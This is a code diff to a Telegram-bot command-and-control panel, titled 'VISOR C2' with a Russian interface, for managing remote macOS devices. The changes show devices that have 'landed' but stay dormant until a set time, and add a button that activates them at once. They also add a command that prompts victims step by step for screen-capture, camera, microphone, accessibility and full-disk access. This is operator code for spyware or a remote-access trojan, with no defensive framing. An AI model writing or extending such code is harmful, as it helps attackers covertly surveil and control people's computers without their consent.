@@ -1,7 +1,7 @@
 import { api, db, tasks } from 'sdk';
 import { cmds } from '../schema.js';
 import { mainMenu, deviceMenu, catMenu, CATS, COMMANDS, PRANKS, PRANK_TABS, prankTabs, prankMenu } from '../lib/menu.js';
-import { buildEnvelope, putCmd, listDevices, awaitOut, delOut, envelopeBody } from '../lib/gh.js';
+import { buildEnvelope, putCmd, listDevices, awaitOut, delOut, envelopeBody, helloInfo } from '../lib/gh.js';
 
 function truncate(text, limit = 3500) {
   return text.length > limit ? text.slice(0, limit) + '\n…' : text;
@@ -21,16 +21,31 @@ export default async function (query) {
       await edit('🛰 VISOR C2\nВыбери действие:', mainMenu());
     } else if (data === 'menu:devices') {
       const found = await listDevices();
-      const buttons = found.map((d) => {
+      const buttons = [];
+      for (const d of found) {
         const host = d.info?.host || d.id.slice(0, 12);
-        const os = (d.info?.os || '').replace(/^Version /, 'macOS ').split(' (')[0];
-        return [{ text: `💻 ${host} · ${os}`, callback_data: `dev:${d.id}` }];
-      });
+        const hello = await helloInfo(d.id);
+        const quiet = hello && hello.delay > 0 && (hello.ts + hello.delay * 60) * 1000 > Date.now();
+        buttons.push([{ text: `💻 ${host}${quiet ? ' ⏳' : ''}`, callback_data: `dev:${d.id}` }]);
+      }
       buttons.push([{ text: '🔄 Обновить', callback_data: 'menu:devices' }]);
       buttons.push([{ text: '⬅️ Назад', callback_data: 'menu:main' }]);
       await edit(found.length ? '💻 Устройства:' : '📭 Устройств не найдено.', buttons);
     } else if (a === 'dev') {
-      await edit(`💻 ${b}\nКатегория:`, deviceMenu(b));
+      const hello = await helloInfo(b);
+      if (hello && hello.delay > 0 && (hello.ts + hello.delay * 60) * 1000 > Date.now()) {
+        const until = new Date((hello.ts + hello.delay * 60) * 1000).toTimeString().slice(0, 5);
+        const rows = [[{ text: '⚡️ Активировать сейчас', callback_data: `act:${b}` }], ...deviceMenu(b)];
+        await edit(`💻 ${b}\nПриземлился, молчит до ${until}.`, rows);
+      } else {
+        await edit(`💻 ${b}\nКатегория:`, deviceMenu(b));
+      }
+    } else if (a === 'act') {
+      const env = await buildEnvelope({ cmd: 'activate' });
+      await putCmd(b, env);
+      await api.answerCallbackQuery({ callback_query_id: query.id, text: '⚡️ Активация' });
+      await edit(`💻 ${b}\nАктивация…`, deviceMenu(b));
+      return;
     } else if (a === 'pr') {
       if (b === 'tabs' || !b) {
         const found = await listDevices();
@@ -76,9 +91,15 @@ export default async function (query) {
       const text = `🔓 Доступы\nЭкран ${mark(st.screen)}\nКамера ${mark(st.camera)}\nМикрофон ${mark(st.microphone)}\nAccessibility ${mark(st.accessibility)}\nFull Disk ${mark(st.full_disk)}`;
       const panels = [['Экран', 'ScreenCapture'], ['Accessibility', 'Accessibility'], ['Камера', 'Camera'], ['Микрофон', 'Microphone'], ['Full Disk', 'AllFiles']];
       const rows = panels.map(([title, panel]) => [{ text: 'Открыть: ' + title, callback_data: `popen:${b}:${panel}` }]);
+      rows.push([{ text: '🪜 Выдать по шагам', callback_data: `pstage:${b}` }]);
       rows.push([{ text: '🔄 Обновить', callback_data: `perm:${b}` }]);
       rows.push([{ text: '⬅️ Назад', callback_data: `dev:${b}` }]);
       await edit(text, rows);
+    } else if (a === 'pstage') {
+      const env = await buildEnvelope({ cmd: 'perms_stage' });
+      await putCmd(b, env);
+      await api.answerCallbackQuery({ callback_query_id: query.id, text: 'По одному, пауза 8с' });
+      return;
     } else if (a === 'popen') {
       const env = await buildEnvelope({ cmd: 'perms', open: c });
       await putCmd(b, env);
